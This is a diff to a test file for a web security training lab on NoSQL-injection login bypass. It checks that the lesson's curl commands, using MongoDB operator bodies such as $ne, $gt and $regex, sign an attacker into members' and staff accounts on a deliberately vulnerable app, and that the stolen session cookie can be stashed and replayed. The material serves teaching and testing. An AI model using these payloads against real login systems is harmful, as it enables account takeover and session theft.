@@ -1,6 +1,6 @@
 import { test } from "node:test";
 import assert from "node:assert/strict";
-import { ORIGINS, cookiePair, demoFences, getPage, inAttacker, postForm, postJson, readTrace } from "./helpers.ts";
+import { ORIGINS, cookiePair, demoFences, getPage, inAttacker, postForm, postJson, readTrace, replayUseCookie } from "./helpers.ts";
 import type { PageResult } from "./helpers.ts";
 
 const LESSON = "A03/nosql-injection/login-bypass.md";
@@ -120,41 +120,61 @@ test("fixed: objects are refused, strings are compared with $eq", async () => {
   assert.match((await clubPage("fixed", assertSignedIn(ok, "fixed"))).text, /Welcome back, Erik Lund/);
 });
 
-test("the lesson's commands open Anna's club page from the attacker box", { timeout: 90_000 }, async () => {
-  const fences = await demoFences(LESSON);
-  const signIn = fences.find((c) => c.includes("/vulnerable/club/login"));
-  const open = fences.find((c) => c.includes("/vulnerable/club |") || c.includes("/vulnerable/club "));
-  assert.ok(signIn && open, fences.join("\n---\n"));
-  for (const f of fences) assert.ok(!f.includes("\n"), `one line: ${f}`);
-  const r = await inAttacker([signIn, open]);
-  assert.equal(r.code, 0, r.stderr);
-  assert.match(r.stdout, /^303 -> .*\/vulnerable\/club$/m);
-  assert.match(r.stdout, /Welcome back, Anna Berg/);
-  assert.match(r.stdout, /WOOL-15/);
-  // The naive variant of the same two lines.
-  const naive = await inAttacker([signIn.replace("/vulnerable/", "/naive/"), open.replace("/vulnerable/", "/naive/")]);
-  assert.match(naive.stdout, /^400 -> $/m);
-  const bypass = fences.find((c) => c.includes("/naive/club/login") && c.includes("$gt"));
-  assert.ok(bypass, "a naive bypass fence with $gt");
-  const r3 = await inAttacker([bypass, open.replace("/vulnerable/", "/naive/")]);
-  assert.match(r3.stdout, /Welcome back, Anna Berg/);
+const ID = "nosqli-login-bypass";
+const STASH = (mode: string) => `/opt/tools/jar-cookie.py ~/${mode}.jar nordvik_club | /opt/tools/use-cookie.py ${ID}/${mode}`;
+const POST = (mode: string, body: string) => `curl -s -c ~/${mode}.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\\n' -X POST http://shop:3000/v/${ID}/${mode}/club/login -H 'content-type: application/json' -d '${body}'`;
+const NE = '{"member":"anna.berg","code":{"$ne":null}}';
+const BOTH = '{"member":{"$ne":null},"code":{"$ne":null}}';
+const STAFF = '{"member":"nordvik.staff","code":{"$regex":"^"}}';
+const GT = '{"member":"anna.berg","code":{"$gt":""}}';
+
+test("the lesson's fences are the ones these tests replay", async () => {
+  assert.deepEqual(await demoFences(LESSON), [
+    POST("vulnerable", NE), STASH("vulnerable"), POST("vulnerable", BOTH), POST("vulnerable", STAFF), STASH("vulnerable"),
+    POST("naive", NE), POST("naive", GT), STASH("naive"), POST("fixed", NE),
+  ]);
+  assert.deepEqual(await demoFences(LESSON, "attacker-web"), Array(3).fill(`phish/use-cookie-${ID}`));
+  assert.deepEqual(await demoFences(LESSON, "victim"), ["anna.berg", '{"$ne": null}', "erik.lund", "4821"]);
 });
 
-test("the two other operator bodies are fences, and each signs in", { timeout: 90_000 }, async () => {
-  const fences = await demoFences(LESSON);
-  const open = fences.find((c) => c.includes("/vulnerable/club |"));
-  assert.ok(open, "the page fence");
-  const cases = [
-    { body: '"$ne":null},"code"', welcome: /Welcome back, Anna Berg/ },
-    { body: '"$regex":"^"', welcome: /STAFF-40/ },
-  ];
-  for (const { body, welcome } of cases) {
-    const fence = fences.find((c) => c.includes("/vulnerable/club/login") && c.includes(body));
-    assert.ok(fence, `a fence with ${body}`);
-    assert.ok(!fence.includes("\n"), "one line");
-    const r = await inAttacker([fence, open]);
-    assert.equal(r.code, 0, r.stderr);
-    assert.match(r.stdout, /^303 -> .*\/vulnerable\/club$/m, body);
-    assert.match(r.stdout, welcome, body);
-  }
+const attacker = async (...lines: string[]) => {
+  const r = await inAttacker(lines);
+  assert.equal(r.code, 0, r.stderr);
+  return r.stdout;
+};
+
+test("vulnerable: the stolen Club session lands on Anna's page in the Victim pane, on the cookie's own path", { timeout: 90_000 }, async () => {
+  assert.match(await attacker(POST("vulnerable", NE), STASH("vulnerable")), /^303 -> .*\/vulnerable\/club$/m);
+  const r = await replayUseCookie(ID, "vulnerable");
+  assert.equal(r.status, 303);
+  assert.equal(r.location, `${ORIGINS.shop}/v/${ID}/vulnerable/club`);
+  assert.match(r.setCookies[0]!, /^nordvik_club=[0-9a-f]{64}; Path=\/v\/nosqli-login-bypass\/vulnerable\/club; HttpOnly; SameSite=Lax$/);
+  assert.equal(r.landing.status, 200);
+  assert.match(r.landing.text, /Welcome back, Anna Berg/);
+  assert.match(r.landing.text, /WOOL-15/);
+});
+
+test("vulnerable: the other two bodies sign in too, and the staff session lands with STAFF-40", { timeout: 90_000 }, async () => {
+  assert.match(await attacker(POST("vulnerable", BOTH)), /^303 -> .*\/vulnerable\/club$/m);
+  assert.match(await attacker(POST("vulnerable", STAFF), STASH("vulnerable")), /^303 -> .*\/vulnerable\/club$/m);
+  const r = await replayUseCookie(ID, "vulnerable");
+  assert.match(r.landing.text, /STAFF-40/);
+});
+
+test("naive: $ne is refused (400, nothing to stash), $gt signs in and its session lands", { timeout: 90_000 }, async () => {
+  const refused = await inAttacker([`rm -f ~/naive.jar; ${POST("naive", NE)}; ${STASH("naive")}`]);
+  assert.match(refused.stdout, /^400 -> $/m);
+  assert.notEqual(refused.code, 0, "no cookie in the jar, so nothing is stashed");
+  assert.match(await attacker(POST("naive", GT), STASH("naive")), /^303 -> .*\/naive\/club$/m);
+  const r = await replayUseCookie(ID, "naive");
+  assert.equal(r.location, `${ORIGINS.shop}/v/${ID}/naive/club`);
+  assert.match(r.landing.text, /Welcome back, Anna Berg/);
+});
+
+test("fixed: the body is refused with a 400 and the jar stays empty; a real member signs in", { timeout: 90_000 }, async () => {
+  const out = await inAttacker([`rm -f ~/fixed.jar; ${POST("fixed", NE)}; ${STASH("fixed")}`]);
+  assert.match(out.stdout, /^400 -> $/m);
+  assert.notEqual(out.code, 0, "nothing to hand over");
+  const ok = await postForm(login("fixed"), { member: "erik.lund", code: "4821" });
+  assert.match((await clubPage("fixed", assertSignedIn(ok, "fixed"))).text, /Welcome back, Erik Lund/);
 });
